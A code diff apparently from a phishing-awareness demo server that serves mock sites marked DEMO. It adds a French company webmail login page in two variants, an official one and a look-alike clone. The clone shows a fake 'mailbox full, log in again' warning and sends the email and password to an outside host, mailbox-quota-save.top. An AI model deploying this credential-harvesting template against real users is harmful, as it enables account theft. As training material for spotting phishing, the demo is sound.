@@ -100,6 +100,24 @@ button{width:100%;margin-top:18px;padding:12px;border:0;border-radius:8px;backgr
 <form method="post" action="/login"><label>Pseudo</label><input name="user" autocomplete="username"><label>Mot de passe</label><input name="password" type="password" autocomplete="current-password"><button>Se connecter</button></form></div>
 ${DEMO_BADGE}</body></html>`;
 
+/** Société Exemple (DEMO) webmail. variant: official (its approved login domain) | clone (look-alike domain). */
+function companyWebmailPage(variant) {
+  const clone = variant === 'clone';
+  const banner = clone
+    ? `<div style="background:#FFF4E5;border:1px solid #F1C27D;color:#7A4B00;border-radius:10px;padding:12px 14px;font-size:14px;margin-bottom:18px">Votre boîte mail est pleine à 99 %. Reconnectez-vous pour éviter la suppression de vos messages.</div>`
+    : '';
+  return `<!doctype html><html lang="fr"><head><meta charset="utf-8"><title>Société Exemple - Webmail</title>
+<style>body{margin:0;font-family:"Segoe UI",Arial,sans-serif;background:#EEF2F7;color:#1F2937}header{background:#4B2E83;color:#fff;padding:16px 24px;font-weight:700;font-size:18px;display:flex;align-items:center;gap:10px}
+.logo{width:34px;height:34px;border-radius:8px;background:#fff;color:#4B2E83;display:grid;place-items:center;font-weight:800}
+.card{max-width:400px;margin:56px auto;background:#fff;border-radius:14px;padding:28px;box-shadow:0 6px 20px rgba(0,0,0,.08)}
+label{display:block;font-size:13px;font-weight:600;margin:14px 0 6px}input{width:100%;box-sizing:border-box;padding:11px 12px;border:1px solid #CBD5E1;border-radius:8px;font-size:15px}
+button{width:100%;margin-top:18px;padding:12px;border:0;border-radius:8px;background:#4B2E83;color:#fff;font-weight:700}</style></head><body>
+<header><span class="logo">SE</span>Société Exemple · Webmail</header><div class="card">${banner}<h2 style="margin-top:0">Connexion à votre messagerie</h2>
+<form method="post" action="${clone ? 'http://mailbox-quota-save.top/in' : '/login'}"><label>Adresse e-mail</label><input name="email" type="email" autocomplete="username" placeholder="prenom.nom@societe-exemple.example">
+<label>Mot de passe</label><input name="password" type="password" autocomplete="current-password"><button>Se connecter</button></form></div>
+${DEMO_BADGE}</body></html>`;
+}
+
 const SITES = {
   'betbank.example': () => betBankPage('official'),
   'www.betbank.example': () => betBankPage('official'),
@@ -108,6 +126,9 @@ const SITES = {
   'sms.example': smsPage,
   'chat.example': chatPage,
   'forum-dev-tunisie.com': forumPage,
+  // Company scenario: the demo company's approved webmail, and a copy of it (company alert + phone push).
+  'mail.societe-exemple.example': () => companyWebmailPage('official'),
+  'webmail-societe-exemple.xyz': () => companyWebmailPage('clone'),
 };
 
 createServer((req, res) => {
